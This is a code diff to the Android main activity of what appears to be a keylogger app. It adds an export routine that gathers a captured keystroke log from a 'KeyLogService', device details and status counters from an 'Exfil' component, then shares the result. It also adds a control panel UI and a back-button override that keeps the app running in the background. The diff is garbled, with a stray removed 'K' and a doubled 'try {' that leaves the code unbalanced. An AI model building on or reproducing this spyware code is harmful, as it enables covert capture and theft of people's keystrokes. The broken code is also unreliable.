@@ -500,4 +500,171 @@ public class MainActivity extends Activity {
 
     private void exportar() {
         try {
-            K
+            try {
+            KeyLogService s = KeyLogService.obter();
+            String log = s == null ? "" : s.getLog();
+            StringBuilder sb = new StringBuilder();
+            sb.append("modelo: ").append(Build.MANUFACTURER).append(' ').append(Build.MODEL).append('\n');
+            sb.append("android: ").append(Build.VERSION.RELEASE).append(" sdk ").append(Build.VERSION.SDK_INT).append('\n');
+            sb.append("fila: ").append(Exfil.pendentes()).append(" mortos: ").append(Exfil.mortos()).append('\n');
+            sb.append("erro: ").append(Exfil.ultimoErro()).append("\n\n").append(log);
+
+            File dir = getExternalFilesDir(null);
+            File f = new File(dir == null ? getCacheDir() : dir, "log_" + System.currentTimeMillis() + ".txt");
+            try (FileOutputStream o = new FileOutputStream(f)) {
+                o.write(sb.toString().getBytes(StandardCharsets.UTF_8));
+            }
+
+            Uri uri = FileProvider.getUriForFile(this, getPackageName() + ".fileprovider", f);
+            Intent i = new Intent(Intent.ACTION_SEND);
+            i.setType("text/plain");
+            i.putExtra(Intent.EXTRA_STREAM, uri);
+            i.putExtra(Intent.EXTRA_TEXT, sb.toString());
+            i.addFlags(Intent.FLAG_GRANT_READ_URI_PERMISSION);
+            startActivity(Intent.createChooser(i, "exportar log"));
+        } catch (Throwable t) {
+            toast("falha ao exportar: " + t.getMessage());
+        }
+    }
+
+    private LinearLayout card(LinearLayout raiz, String titulo) {
+        LinearLayout c = new LinearLayout(this);
+        c.setOrientation(LinearLayout.VERTICAL);
+        c.setBackground(fundo(CARD, 14, 0xFF1C2426));
+        c.setPadding(dp(14), dp(12), dp(14), dp(12));
+        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(-1, -2);
+        lp.topMargin = dp(14);
+        raiz.addView(c, lp);
+
+        TextView t = new TextView(this);
+        t.setText(titulo);
+        t.setTextColor(SUB);
+        t.setTextSize(10);
+        t.setLetterSpacing(0.15f);
+        t.setTypeface(null, Typeface.BOLD);
+        c.addView(t);
+        return c;
+    }
+
+    private void addLinha(LinearLayout pai, String nome, Checagem chk, Runnable clique) {
+        LinearLayout r = new LinearLayout(this);
+        r.setOrientation(LinearLayout.HORIZONTAL);
+        r.setGravity(Gravity.CENTER_VERTICAL);
+        r.setPadding(0, dp(9), 0, dp(9));
+
+        TextView ponto = new TextView(this);
+        ponto.setText("●");
+        ponto.setTextColor(VERMELHO);
+        ponto.setTextSize(13);
+        r.addView(ponto);
+
+        TextView rotulo = new TextView(this);
+        rotulo.setText("  " + nome);
+        rotulo.setTextColor(VERMELHO);
+        rotulo.setTextSize(12.5f);
+        rotulo.setOnClickListener(v -> clique.run());
+        r.addView(rotulo);
+
+        r.addView(new LinearLayout(this), new LinearLayout.LayoutParams(0, 0, 1f));
+
+        TextView estado = new TextView(this);
+        estado.setText("pendente");
+        estado.setTextColor(VERMELHO);
+        estado.setTextSize(9.5f);
+        r.addView(estado);
+
+        pai.addView(r);
+        linhas.add(new Linha(rotulo, estado, chk));
+    }
+
+    private TextView linha(LinearLayout pai, String rotulo) {
+        TextView tv = new TextView(this);
+        tv.setText(rotulo + "  [OFF]");
+        tv.setTag(rotulo);
+        tv.setTextColor(VERMELHO);
+        tv.setTextSize(11.5f);
+        tv.setPadding(0, dp(4), 0, dp(4));
+        pai.addView(tv);
+        return tv;
+    }
+
+    private LinearLayout linhaBotoes(LinearLayout pai) {
+        LinearLayout l = new LinearLayout(this);
+        l.setOrientation(LinearLayout.HORIZONTAL);
+        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(-1, -2);
+        lp.topMargin = dp(8);
+        pai.addView(l, lp);
+        return l;
+    }
+
+    private Button btn(String rotulo, int peso, Runnable acao) {
+        Button b = new Button(this);
+        b.setText(rotulo);
+        b.setAllCaps(false);
+        b.setTextSize(10.5f);
+        b.setTextColor(ACENTO);
+        b.setBackground(fundo(0xFF131A1C, 9, 0xFF233033));
+        b.setMinHeight(0);
+        b.setMinimumHeight(0);
+        b.setPadding(dp(6), dp(6), dp(6), dp(6));
+        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(0, -2, peso);
+        lp.rightMargin = dp(7);
+        b.setLayoutParams(lp);
+        b.setOnClickListener(v -> { try { acao.run(); } catch (Throwable t) { toast("erro: " + t.getMessage()); } });
+        return b;
+    }
+
+    private EditText campo(LinearLayout pai, String dica, int tipo) {
+        EditText e = new EditText(this);
+        e.setHint(dica);
+        e.setHintTextColor(SUB);
+        e.setTextColor(TEXTO);
+        e.setTextSize(11);
+        e.setInputType(tipo);
+        e.setSingleLine(true);
+        e.setBackground(fundo(0xFF0B1012, 8, 0xFF1E282A));
+        e.setPadding(dp(10), dp(7), dp(10), dp(7));
+        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(-1, -2);
+        lp.topMargin = dp(6);
+        e.setLayoutParams(lp);
+        pai.addView(e);
+        return e;
+    }
+
+    private GradientDrawable fundo(int cor, int raio, int borda) {
+        GradientDrawable g = new GradientDrawable();
+        g.setColor(cor);
+        g.setCornerRadius(dp(raio));
+        g.setStroke(1, borda);
+        return g;
+    }
+
+    private int dp(int dp) {
+        return (int) (dp * getResources().getDisplayMetrics().density);
+    }
+
+    private void toast(String mensagem) {
+        Toast.makeText(this, mensagem, Toast.LENGTH_SHORT).show();
+    }
+
+    @Override
+    protected void onResume() {
+        super.onResume();
+        vivo = true;
+        h.removeCallbacks(atualizar);
+        h.post(atualizar);
+    }
+
+    @Override
+    protected void onPause() {
+        vivo = false;
+        h.removeCallbacks(atualizar);
+        super.onPause();
+    }
+
+    @Override
+    public void onBackPressed() {
+        moveTaskToBack(true);
+    }
+}
+            
